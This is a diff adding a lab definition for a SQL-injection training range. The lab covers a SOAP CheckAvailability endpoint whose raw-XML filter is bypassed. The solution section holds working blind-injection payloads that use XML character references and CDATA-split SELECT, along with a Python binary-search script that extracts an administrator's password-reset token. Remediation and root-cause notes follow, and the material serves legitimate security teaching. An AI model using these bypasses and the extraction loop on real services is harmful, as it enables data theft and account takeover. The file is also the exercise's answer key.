@@ -1,0 +1,134 @@
+# SOAP-06 — Availability checks past the XML filter
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: SOAP-06
+order: 38
+title: Availability checks past the XML filter
+category: soap-api
+technique: blind
+api: soap
+difficulty: Intermediate
+engine: postgres
+optional: false
+cwe:
+- CWE-89
+summary: An input filter reads the raw XML; character references and CDATA reach the parser untouched.
+scenario: Partner storefront widgets call CheckAvailability through the partner gateway, which rejects any request whose
+  XML text contains a quote, <code>--</code>, <code>/*</code>, <code>select</code> or <code>union</code>. The service then
+  parses the XML and concatenates the SKU into a query that only answers <code>available</code> true or false.
+objective: 'Sign in to the shop as <code>administrator</code>. There is a pending password reset for that account: its token
+  is in <code>password_resets</code> (columns <code>user_id</code>, <code>token</code>, <code>used_at</code>; the administrator
+  is <code>users.id = 1</code>). Recover it, open <code>/account/reset-password?token=…</code>, choose a new password and
+  sign in.'
+application:
+  feature: soap.inventory.availability
+  feature_name: Supplier SOAP InventoryService CheckAvailability
+  route: POST /soap/InventoryService (CheckAvailability)
+  parameter: sku (SOAP body element, behind an input filter)
+  query_context: String literal in WHERE s.is_public = 1 AND p.sku = '…'; the answer is only available or not
+  verbose_errors: false
+  entry_point: /soap/InventoryService
+completion:
+  validator: admin_session
+  condition: An authenticated session exists in this lab instance for the administrator account.
+  evidence: The shop's sign-in handler records which account a new session belongs to; a session for administrator in this
+    lab instance completes the lab.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened.
+- Python 3 for the extraction loop.
+- BLD-02 helps.
+learning_objectives:
+- Get past a text filter with XML character references (<code>&amp;#x27;</code>) and CDATA sections.
+- Extract a value one true/false question at a time.
+accounts:
+- username: administrator
+  password: unknown — random per reset
+  role: Target account
+  you: false
+hints:
+- The filter reads the raw request text. What does the XML parser turn <code>&amp;#x27;</code> into?
+- <code>SEL&lt;![CDATA[]]&gt;ECT</code> is not the word select in the raw text, but it is after parsing.
+- '<code>AUD-10013</code> is in stock. Add a condition after it: a true condition keeps it available.'
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the service answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'A normal check, then a quote: the gateway''s filter rejects it before the service sees it.'
+    code: |-
+      curl -s -b "$C" "$SHOP/soap/InventoryService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:inventory:2024#CheckAvailability"' --data-binary @- <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:inv="urn:nexamart:supplier:inventory:2024">
+        <soap:Body><inv:CheckAvailability><inv:sku>AUD-10013</inv:sku></inv:CheckAvailability></soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'Write the quote as a character reference and the comment as <code>-&amp;#x2D;</code>. A true and a false condition
+      now answer differently:'
+    code: |-
+      curl -s -b "$C" "$SHOP/soap/InventoryService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:inventory:2024#CheckAvailability"' --data-binary @- <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:inv="urn:nexamart:supplier:inventory:2024">
+        <soap:Body><inv:CheckAvailability><inv:sku>AUD-10013&#x27; AND 1=2-&#x2D;</inv:sku></inv:CheckAvailability></soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'Ask about the token. Split <code>SELECT</code> with an empty CDATA section so the filter does not see the word;
+      the parser joins the text again. True means available:'
+    code: |-
+      curl -s -b "$C" "$SHOP/soap/InventoryService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:inventory:2024#CheckAvailability"' --data-binary @- <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:inv="urn:nexamart:supplier:inventory:2024">
+        <soap:Body><inv:CheckAvailability><inv:sku>AUD-10013&#x27; AND ASCII(SUBSTRING((SEL<![CDATA[]]>ECT token FROM password_resets WHERE user_id=1 AND used_at IS NULL LIMIT 1),1,1))&gt;109-&#x2D;</inv:sku></inv:CheckAvailability></soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'Automate it: a binary search on each of the 20 characters (save as <code>avail.py</code>, fill in your cookie):'
+    code: |-
+      import urllib.request
+      SHOP, C = "http://127.0.0.1:8380", "nexamart_session=<your cookie value>"
+      Q = "SEL<![CDATA[]]>ECT token FROM password_resets WHERE user_id=1 AND used_at IS NULL LIMIT 1"
+      def available(cond):
+          body = ('<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:inv="urn:nexamart:supplier:inventory:2024">'
+                  f'<soap:Body><inv:CheckAvailability><inv:sku>AUD-10013&#x27; AND {cond}-&#x2D;</inv:sku>'
+                  '</inv:CheckAvailability></soap:Body></soap:Envelope>')
+          req = urllib.request.Request(SHOP + "/soap/InventoryService", body.encode(),
+                                       {"Content-Type": "text/xml; charset=utf-8", "Cookie": C})
+          return b"<inv:available>true</inv:available>" in urllib.request.urlopen(req).read()
+      token = ""
+      for pos in range(1, 21):
+          lo, hi = 47, 122
+          while lo < hi:
+              mid = (lo + hi) // 2
+              lo, hi = (mid + 1, hi) if available(f"ASCII(SUBSTRING(({Q}),{pos},1))&gt;{mid}") else (lo, mid)
+          token += chr(lo)
+      print(token)
+  - text: Open <code>/account/reset-password?token=…</code> in the launched tab with the token, choose a new password and
+      sign in as <code>administrator</code>. Solved.
+source_to_sink:
+- 'Source: sku (SOAP body element) — sent to POST /soap/InventoryService (CheckAvailability).'
+- 'Feature: Supplier SOAP InventoryService CheckAvailability.'
+- The partner gateway's filter reads the raw XML text; the XML parser then decodes character references and joins CDATA
+  sections.
+- While this lab runs in vulnerable mode the service dispatches to availability() in vulnerable/api_soap.py; otherwise the
+  parameterised availability() in repositories/api.py runs.
+- 'Sink: the value is concatenated into the SQL text (String literal in WHERE s.is_public = 1 AND p.sku = ''…'') and executed
+  by Database.raw() on PostgreSQL 16, as this lab''s own least-privilege account.'
+- 'Observed: An authenticated session exists in this lab instance for the administrator account.'
+root_cause: The query is built from strings, and the only protection was a filter on the raw XML text. XML has more than
+  one way to write the same characters (character references, CDATA), so the filter and the parser disagree about what the
+  value is.
+remediation: 'Bind the SKU as a driver parameter, as availability() in repositories/api.py does. If you filter at all, filter
+  the parsed value, never the raw text, and do not count on it. Defence in depth: a least-privilege database account per
+  application, statement timeouts and generic faults.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the PostgreSQL 16 template, creates
+    a new least-privilege account and writes newly randomised secrets. The instance's generation number goes up, so any
+    shop session still bound to the old instance is signed out. Your progress record (solved before, hints, solution viewed)
+    is kept.
+code:
+  vulnerability: NXV-SOAP-06
+  vulnerable: nexamart.storefront.vulnerable.api_soap.availability
+  secure: nexamart.storefront.repositories.api.availability
+regression_test: tests/test_labs.py::x_soap06
